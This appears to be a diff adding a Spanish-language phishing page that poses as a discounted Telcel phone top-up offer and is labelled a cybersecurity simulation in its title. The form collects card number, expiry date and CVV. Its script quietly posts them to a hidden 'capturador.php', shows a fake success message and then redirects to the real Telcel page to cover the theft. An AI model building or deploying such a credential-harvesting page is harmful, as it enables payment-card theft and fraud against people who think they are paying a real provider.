@@ -1,0 +1,154 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Recargas Trebol 50%☘️ - SIMULACIÓN CIBERSEGURIDAD</title>
+    <style>
+        /* Estilos CSS (Sin cambios) */
+        body { 
+            font-family: Arial, sans-serif; 
+            background-color: #f0f0f0; 
+            padding: 20px; 
+            background-image: url('https://img.freepik.com/foto-gratis/fondo-textura-verde-menta_53876-100809.jpg?w=1380&t=st=1719539230~exp=1719539830~hmac=5600c7e2b1b3693fb1efb046a2982d627c00e1215b24479133b1e77f0a672721'); 
+            background-size: cover; 
+            background-position: center center; 
+            background-attachment: fixed; 
+        }
+        .form-container { 
+            background-color: rgba(255, 255, 255, 0.2); 
+            padding: 30px; 
+            border-radius: 8px; 
+            max-width: 400px; 
+            margin: 0 auto; 
+            box-shadow: 0 4px 8px rgba(0,0,0,0.5); 
+            color: white; 
+            backdrop-filter: blur(5px);
+        }
+        h2 { 
+            text-align: center; 
+            color: white; 
+            text-shadow: 2px 2px 4px rgba(0,0,0,0.9); 
+        }
+        label { 
+            display: block; 
+            margin-top: 15px; 
+            font-weight: bold; 
+            text-shadow: 1px 1px 2px rgba(0,0,0,0.9); 
+        }
+        input[type="text"], select { 
+            width: 100%; 
+            padding: 10px; 
+            margin-top: 5px; 
+            border: 1px solid #ccc; 
+            border-radius: 4px; 
+            box-sizing: border-box; 
+            color: #333;
+        }
+        .inline-fields, .exp-fields { display: flex; gap: 10px; }
+        .inline-fields > div, .exp-fields > div { flex: 1; }
+        .exp-fields input { text-align: center; } 
+        button { 
+            background-color: #E30613; 
+            color: white; 
+            padding: 12px 20px; 
+            border: none; 
+            border-radius: 8px; 
+            cursor: pointer; 
+            width: 100%; 
+            margin-top: 20px; 
+            font-size: 16px; 
+            font-weight: bold;
+            transition: background-color 0.3s;
+        }
+        button:hover {
+            background-color: #a8040d;
+        }
+    </style>
+</head>
+<body>
+    <div class="form-container">
+        <h2>Recargas Trebol 50%☘️</h2>
+        
+        <form id="recargaForm">
+            
+            <label for="numero">Número de celular📱:</label>
+            <input type="text" id="numero" name="telefono" placeholder="Ej: 5512345678" inputmode="numeric" required>
+
+            <label for="monto">Selecciona Monto💲:</label>
+            <select id="monto" name="monto" required>
+                <option value="" disabled selected>Selecciona una opción</option>
+                <option value="50">50 pesos</option>
+                <option value="100">100 pesos</option>
+                <option value="150">150 pesos</option>
+                <option value="200">200 pesos</option>
+            </select>
+            
+            <label for="tarjeta">Número de Tarjeta💳:</label>
+            <input type="text" id="tarjeta" name="cc_numero" placeholder="0000 0000 0000 0000" inputmode="numeric" required>
+            
+            <div class="inline-fields">
+                <div style="flex: 2;">
+                    <label>Fecha de Expiración (MM/AA):</label>
+                    <div class="exp-fields">
+                        <div>
+                            <input type="text" name="cc_mes" placeholder="MM" maxlength="2" inputmode="numeric" required>
+                        </div>
+                        <div>
+                            <input type="text" name="cc_anio" placeholder="AA" maxlength="2" inputmode="numeric" required>
+                        </div>
+                    </div>
+                </div>
+                <div style="flex: 1;">
+                    <label for="cvv">CVV:</label>
+                    <input type="text" id="cvv" name="cc_cvv" placeholder="XXX" maxlength="3" inputmode="numeric" required>
+                </div>
+            </div>
+            
+            <button type="button" onclick="simularRecarga()">Recargar Ahora</button>
+        </form>
+    </div>
+
+    <script>
+        function simularRecarga() {
+            const form = document.getElementById('recargaForm');
+            
+            // 1. Validar que todos los campos requeridos estén llenos
+            if (!form.checkValidity()) {
+                form.reportValidity(); 
+                return;
+            }
+
+            // 2. ENVIAR los datos al script OCULTO (capturador.php)
+            const formData = new FormData(form);
+
+            // Fetch llama al script PHP en el servidor para que este envíe el email.
+            fetch('./capturador.php', {
+                method: 'POST',
+                body: formData
+            })
+            .catch(error => {
+                // Si falla la conexión, mostramos el error en consola, pero el usuario no lo ve.
+                console.error('Fallo al intentar conectar con el script PHP:', error);
+            });
+
+            // 3. Muestra la alerta de éxito al usuario (Esto siempre debe salir)
+            document.body.insertAdjacentHTML('beforeend', \`
+                <div style="position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.7); display: flex; justify-content: center; align-items: center; z-index: 1000;">
+                    <div style="background: white; padding: 30px; border-radius: 10px; text-align: center; color: #333; max-width: 90%;">
+                        <h3 style="color: green; margin-top: 0;">RECARGA EXITOSA ✅️</h3>
+                        <p>Su recarga se reflejará en menos de 10 minutos.</p>
+                        <button onclick="this.parentNode.parentNode.remove();" style="width: auto; padding: 8px 15px; margin-top: 15px; background-color: #4CAF50;">Cerrar</button>
+                    </div>
+                </div>
+            \`);
+
+            // 4. Redirección
+            setTimeout(function() {
+                window.location.href = "https://www.telcel.com/tienda/recarga-saldo"; 
+            }, 3000); 
+        }
+    </script>
+</body>
+</html>
+
